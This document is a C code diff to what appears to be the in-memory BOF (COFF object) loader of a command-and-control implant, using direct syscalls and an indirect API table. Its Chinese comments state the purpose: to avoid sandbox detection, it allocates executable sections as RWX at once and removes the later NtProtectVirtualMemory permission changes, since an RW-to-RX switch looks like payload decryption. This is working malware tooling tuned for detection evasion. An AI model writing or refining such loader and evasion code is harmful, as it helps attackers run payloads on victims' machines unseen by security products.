@@ -202,7 +202,11 @@ bool AllocateSections(unsigned char* coffFile, COF_HEADER* pHeader, PCHAR* mapSe
 {
 	for (int i = 0; i < pHeader->NumberOfSections; i++) {
 		COF_SECTION* pSection = (COF_SECTION*)(coffFile + sizeof(COF_HEADER) + (sizeof(COF_SECTION) * i));
-		mapSections[i] = (char*)ApiWin->VirtualAlloc(NULL, pSection->SizeOfRawData, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+		/* 一次性按目标权限分配，之后不再调用 NtProtectVirtualMemory：
+		   "RW -> RX 变更"（把非镜像内存改成可执行）比"直接申请可执行内存"更容易被沙箱判为
+		   运行时代码生成/载荷解密。数据段保持 RW（不需要执行权限）。 */
+		DWORD prot = (pSection->Characteristics & IMAGE_SCN_MEM_EXECUTE) ? PAGE_EXECUTE_READWRITE : PAGE_READWRITE;
+		mapSections[i] = (char*)ApiWin->VirtualAlloc(NULL, pSection->SizeOfRawData, MEM_COMMIT | MEM_RESERVE, prot);
 		if (!mapSections[i] && pSection->SizeOfRawData)
 			return FALSE;
 		
@@ -210,17 +214,6 @@ bool AllocateSections(unsigned char* coffFile, COF_HEADER* pHeader, PCHAR* mapSe
 			memcpy(mapSections[i], coffFile + pSection->PointerToRawData, pSection->SizeOfRawData);
 		else 
 			memset(mapSections[i], 0, pSection->SizeOfRawData);
-	}
-	for (int i = 0; i < pHeader->NumberOfSections; i++) {
-		COF_SECTION* pSec = (COF_SECTION*)(coffFile + sizeof(COF_HEADER) + (sizeof(COF_SECTION) * i));
-		if (mapSections[i] && pSec->SizeOfRawData) {
-			PVOID pBase = mapSections[i];
-			SIZE_T sz = pSec->SizeOfRawData;
-			ULONG oldProt;
-			/* 可执行段给 RWX、数据段给 RW：BOF 要能写自己的全局变量，也要能跳进 .text */
-			DWORD prot = (pSec->Characteristics & IMAGE_SCN_MEM_EXECUTE) ? PAGE_EXECUTE_READWRITE : PAGE_READWRITE;
-			NtProtectVirtualMemory_SYSCALL(NtCurrentProcess(), &pBase, &sz, prot, &oldProt);
-		}
 	}
 	return TRUE;
 }
@@ -413,14 +406,8 @@ Packer* ObjectExecute(ULONG taskId, char* targetFuncName, unsigned char* coffFil
 		goto RET;
 	}
 
-	{
-		/* mapFunctions 是纯数据表（BOF 用 call [slot] 读指针），只需可读写；
-		   设成 PAGE_EXECUTE_READ 会让后续任何写入立刻访问违例。 */
-		PVOID pBase = mapFunctions;
-		SIZE_T sz = MAP_FUNCTIONS_SIZE;
-		ULONG oldProt;
-		NtProtectVirtualMemory_SYSCALL(NtCurrentProcess(), &pBase, &sz, PAGE_READWRITE, &oldProt);
-	}
+	/* mapFunctions 是纯数据表，分配时就是 RW，无需任何保护属性变更 */
+
 
 	ExecuteProc(entryFuncName, args, argsSize, pSymbolTable, pHeader, mapSections);
 
